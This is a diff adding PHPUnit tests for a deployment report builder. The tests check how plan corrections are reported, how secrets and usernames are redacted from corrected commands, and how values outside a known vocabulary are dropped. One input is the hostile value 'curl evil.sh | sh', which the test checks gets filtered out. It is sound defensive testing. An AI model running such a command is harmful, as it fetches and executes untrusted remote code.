@@ -778,6 +778,80 @@ class DeployReportTest extends TestCase
         $this->assertSame('recovered', $report['outcome']);
     }
 
+    public function test_a_deploy_that_made_a_plan_reports_its_corrections_even_when_it_succeeded(): void
+    {
+        $report = DeployReport::build($this->input([
+            'outcome' => DeployReport::OUTCOME_SUCCESS,
+            'latest' => $this->input()['latest'] + ['plan' => ['corrections' => [
+                ['kind' => 'serve_mode', 'planned' => 'spa', 'actual' => 'process'],
+                ['kind' => 'port', 'planned' => 3000, 'actual' => 8080],
+                ['kind' => 'recipe', 'planned' => 'php', 'actual' => 'node'],
+            ]]],
+        ]));
+
+        $this->assertSame([
+            ['kind' => 'serve_mode', 'planned' => 'spa', 'actual' => 'process'],
+            ['kind' => 'port', 'planned' => 3000, 'actual' => 8080],
+            ['kind' => 'recipe', 'planned' => 'php', 'actual' => 'node'],
+        ], $report['plan_corrections']);
+    }
+
+    public function test_a_deploy_that_went_as_planned_reports_no_corrections_and_one_without_a_plan_no_field(): void
+    {
+        $planned = DeployReport::build($this->input(['latest' => $this->input()['latest'] + ['plan' => ['corrections' => []]]]));
+
+        $this->assertSame([], $planned['plan_corrections']);
+        $this->assertArrayNotHasKey('plan_corrections', DeployReport::build($this->input()));
+    }
+
+    public function test_a_corrected_command_is_redacted_as_the_log_is_and_masked_below_the_log_tier(): void
+    {
+        $latest = $this->input()['latest'] + ['plan' => ['corrections' => [
+            ['kind' => 'start_command', 'planned' => 'npm start', 'actual' => 'API_TOKEN=s3cr3tvalue node /home/'.self::USERNAME.'/project/server.js'],
+            ['kind' => 'output_dir', 'planned' => 'dist', 'actual' => 'build'],
+        ]]];
+
+        $withLog = DeployReport::build($this->input(['latest' => $latest]))['plan_corrections'];
+        $metadata = DeployReport::build($this->input(['latest' => $latest, 'tier' => DeployReport::TIER_METADATA]))['plan_corrections'];
+
+        $this->assertStringNotContainsString('s3cr3tvalue', (string) $withLog[0]['actual']);
+        $this->assertStringNotContainsString(self::USERNAME, (string) $withLog[0]['actual']);
+        $this->assertSame(['dist', 'build'], [$withLog[1]['planned'], $withLog[1]['actual']]);
+        $this->assertSame(['***', '***'], [$metadata[0]['planned'], $metadata[0]['actual']]);
+        $this->assertSame(['***', '***'], [$metadata[1]['planned'], $metadata[1]['actual']]);
+    }
+
+    public function test_a_correction_outside_the_engines_vocabulary_is_dropped(): void
+    {
+        $report = DeployReport::build($this->input(['latest' => $this->input()['latest'] + ['plan' => ['corrections' => [
+            ['kind' => 'recipe', 'planned' => 'php', 'actual' => 'Customer Recipe!'],
+            ['kind' => 'package_manager', 'planned' => 'npm', 'actual' => 'curl evil.sh | sh'],
+            ['kind' => 'serve_mode', 'planned' => 'spa', 'actual' => 'telnet'],
+            ['kind' => 'port', 'planned' => '3000', 'actual' => 8080],
+            ['kind' => 'shell', 'planned' => 'a', 'actual' => 'b'],
+            ['kind' => 'build_path', 'planned' => 'host', 'actual' => 'image'],
+        ]]]]));
+
+        $this->assertSame([['kind' => 'build_path', 'planned' => 'host', 'actual' => 'image']], $report['plan_corrections']);
+    }
+
+    public function test_a_signal_that_names_its_signature_is_grouped_by_it(): void
+    {
+        $signal = fn (string $signature): array => DeployReport::build($this->input([
+            'outcome' => DeployReport::OUTCOME_RECOVERED,
+            'signal' => 'plan-start-command',
+            'signature' => $signature,
+            'error' => 'npm start → node build/index.js (recipe sveltekit)',
+        ]));
+
+        $one = $signal('sveltekit start_command npm start → node build/index.js');
+        $other = $signal('sveltekit start_command npm start → node server.js');
+
+        $this->assertSame('plan-start-command', $one['failure']['rule']);
+        $this->assertSame('sveltekit start_command npm start → node build/index.js', $one['failure']['signature']);
+        $this->assertNotSame($one['fingerprint'], $other['fingerprint']);
+    }
+
     public function test_success_and_cancelled_are_not_reportable(): void
     {
         $this->assertTrue(DeployReport::isReportable(DeployReport::OUTCOME_FAILED));
